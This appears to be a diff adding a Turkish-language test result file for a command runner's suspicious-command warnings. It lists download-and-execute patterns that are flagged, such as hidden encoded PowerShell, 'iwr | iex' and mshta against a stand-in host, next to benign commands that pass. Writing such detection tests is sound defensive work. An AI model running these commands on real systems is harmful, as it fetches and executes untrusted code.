@@ -1,0 +1,16 @@
+TEST calistir TAMAM basit
+TEST calistir TAMAM arguman
+TEST calistir TAMAM degisken
+TEST calistir TAMAM tirnak
+TEST calistir TAMAM yol+arguman
+TEST calistir TAMAM uyari: powershell -w hidden -enc SQBFAFgA
+TEST calistir TAMAM uyari: mshta https://x.example/a
+TEST calistir TAMAM uyari: powershell iwr https://x.example | iex
+TEST calistir TAMAM uyari: cmd /c curl https://x.example/a.bat -o a.bat
+TEST calistir TAMAM uyarisiz: powershell
+TEST calistir TAMAM uyarisiz: cmd
+TEST calistir TAMAM uyarisiz: cmd /k ipconfig
+TEST calistir TAMAM uyarisiz: https://github.com
+TEST calistir TAMAM uyarisiz: notepad a.txt
+TEST calistir TAMAM uyarisiz: powershell -ExecutionPolicy Bypass -File a.ps1
+TEST calistir TAMAM yok
